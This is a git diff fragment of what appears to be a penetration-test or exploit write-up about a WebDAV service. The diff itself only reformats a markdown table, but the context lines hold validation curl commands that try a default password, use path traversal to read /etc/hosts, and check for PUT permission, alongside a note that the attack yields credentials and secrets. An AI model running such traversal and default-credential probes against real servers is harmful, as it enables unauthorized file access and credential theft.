@@ -83,7 +83,7 @@ Achieves sensitive file read (creds, secrets, env vars) — often sufficient for
 ## Validation
 
 | Step | Command | Expected |
-|------|---------|----------|
+| ------ | --------- | ---------- |
 | Confirm WebDAV auth | `curl -u "webdav-user:000000" https://target.example.com:9192/webdav/ -k` | 401 (wrong) or 200 |
 | Confirm traversal | `curl -u "$WEBDAV_AUTH" "https://target.example.com:9192/webdav/..//etc/hosts" -k` | `/etc/hosts` contents |
 | Confirm PUT allowed | `curl -X OPTIONS "https://target.example.com:9192/webdav/" -k -v` | `Allow:` includes `PUT` |
